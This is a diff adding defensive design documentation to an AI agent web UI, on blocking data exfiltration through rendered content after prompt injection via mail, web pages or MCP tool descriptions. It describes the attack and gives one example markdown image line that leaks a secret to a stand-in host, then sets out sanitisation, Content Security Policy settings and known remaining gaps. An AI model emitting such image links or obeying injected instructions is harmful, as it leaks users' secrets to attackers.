@@ -604,6 +604,28 @@ project-name/
 - Proper HTTP status codes
 - CORS configuration for web client
 
+### Exfiltration through rendering
+
+An agent that read a prompt injection (a mail, a web page, a tool description of an MCP server) can try to leak
+what it read without any tool, through something the browser fetches on its own: `![x](https://evil/?d=<secret>)`
+in an answer is enough. The rule: **nothing rendered may make the browser contact another host without a click**.
+Links stay, following one is a decision of the user.
+
+- **Markdown** (`renderSanitizedMarkdown`, `libs/agentos-ui`): the single pipeline of the UI (chat, delegation
+  outcomes, exchange editor, and the `agentosMarkdown` pipe for tool descriptions and skills). Its own DOMPurify
+  instance removes `srcset`, every `src` / `poster` / `background` / `xlink:href` that is not same-origin,
+  `data:image/` or `blob:`, the `style` attribute, and the tags that load or embed (`video`, `audio`, `picture`,
+  `iframe`, `object`, `form`, `link`, `style`, `svg`...). A blocked image keeps its alt text, marked
+  `data-blocked="external-resource"`.
+- **Content Security Policy** (`apps/server/src/lib/content-security-policy.ts`): the safety net, set by Express on
+  every response. `img-src 'self' data: blob: https://gravatar.com`, `media-src`, `connect-src 'self'` (blocks the
+  `fetch` of a script in the sandboxed HTML preview, whose `srcdoc` inherits the policy), `frame-src 'self' blob:`,
+  `object-src 'none'`, `base-uri`, `form-action`. No `default-src` / `script-src`: Angular, its inline styles and
+  the fonts stay untouched. Report-Only by default; `CODAY_CSP_ENFORCE=true` makes it blocking. In development
+  `connect-src` also allows `ws:` for the HMR socket.
+- **Still open**: deceptive links (one click), `window.open` from the HTML preview (`allow-popups`: navigations are
+  not covered by a CSP), an agent holding an HTTP or MCP tool (agent configuration, not UI).
+
 ## Performance Optimizations
 
 **Agent System**:
